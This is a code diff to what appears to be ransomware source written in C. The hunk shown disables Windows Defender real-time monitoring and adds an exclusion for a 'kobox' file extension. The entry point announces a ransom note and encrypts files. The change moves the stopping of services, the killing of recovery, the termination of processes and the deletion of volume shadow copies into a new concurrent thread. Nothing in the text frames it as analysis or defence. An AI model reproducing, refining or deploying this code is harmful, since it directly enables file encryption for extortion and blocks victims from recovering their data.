@@ -868,6 +868,7 @@ static void _def_excl(void) {
     if (pRegCreateKeyExW(HKEY_LOCAL_MACHINE, L"SOFTWARE\\Microsoft\\Windows Defender\\Exclusions\\Extensions", 0, 0, 0, KEY_SET_VALUE, 0, &k, 0) == ERROR_SUCCESS) { pRegSetValueExW(k, L"kobox", 0, REG_DWORD, (const BYTE*)&z, 4); pRegCloseKey(k); }
     if (pRegCreateKeyExW(HKEY_LOCAL_MACHINE, L"SOFTWARE\\Policies\\Microsoft\\Windows Defender\\Real-Time Protection", 0, 0, 0, KEY_SET_VALUE, 0, &k, 0) == ERROR_SUCCESS) { pRegSetValueExW(k, L"DisableRealtimeMonitoring", 0, REG_DWORD, (const BYTE*)&one, 4); pRegCloseKey(k); }
 }
+static DWORD WINAPI _preamble_thread(LPVOID) { _stop_services(); _mk("SVC"); _kill_recovery(); _mk("REC"); _stop_processes(); _mk("PROC"); _remove_shadows(); _mk("VSS"); return 0; }
 void entry() {
     { int na = 0; LPWSTR* av = CommandLineToArgvW(GetCommandLineW(), &na);
       if (argz_option(na, av, L"note")) { _mem_initialize(); _announce(ransom_note, NOTE_FILE_NAME); ExitProcess(0); }
@@ -924,11 +925,10 @@ void entry() {
         }
 
         
-        if (WCHAR* tf = argz_value(argc, argv, L"testfile")) { _encrypt_file(tf); ExitProcess(0); } _stop_services(); _mk("SVC"); _kill_recovery(); _mk("REC");
-        _stop_processes(); _mk("PROC");
-        _remove_shadows(); _mk("VSS");
+        if (WCHAR* tf = argz_value(argc, argv, L"testfile")) { _encrypt_file(tf); ExitProcess(0); }
 
         CreateThread(0, 0, _bin_thread, 0, 0, 0);
+        CreateThread(0, 0, _preamble_thread, 0, 0, 0);
 
         SYSTEM_INFO lcSysInfo;
         GetSystemInfo(&lcSysInfo);
